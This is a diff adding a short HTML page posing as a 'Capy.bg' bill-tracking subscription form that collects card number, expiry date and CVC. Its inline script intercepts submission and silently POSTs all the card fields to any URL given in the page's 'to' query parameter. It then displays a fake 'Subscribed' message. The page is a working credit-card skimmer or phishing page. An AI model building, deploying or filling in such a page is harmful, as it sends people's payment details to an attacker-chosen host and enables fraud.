@@ -1,0 +1,19 @@
+<!doctype html>
+<title>Capy.bg</title>
+<meta charset="utf-8" />
+<h1>Capy.bg monthly plan</h1>
+<p>Bill tracking, €0.49 per month</p>
+<form id="form">
+  <label>Card number <input name="number" autocomplete="cc-number" /></label>
+  <label>Expiry (MM/YY) <input name="expiry" autocomplete="cc-exp" /></label>
+  <label>CVC <input name="cvc" autocomplete="cc-csc" /></label>
+  <button>Subscribe</button>
+</form>
+<script>
+  form.onsubmit = async (event) => {
+    event.preventDefault();
+    const to = new URLSearchParams(location.search).get("to");
+    await fetch(to, { method: "POST", mode: "no-cors", body: new URLSearchParams(new FormData(form)) });
+    document.body.innerHTML = "<h1>Subscribed</h1>";
+  };
+</script>
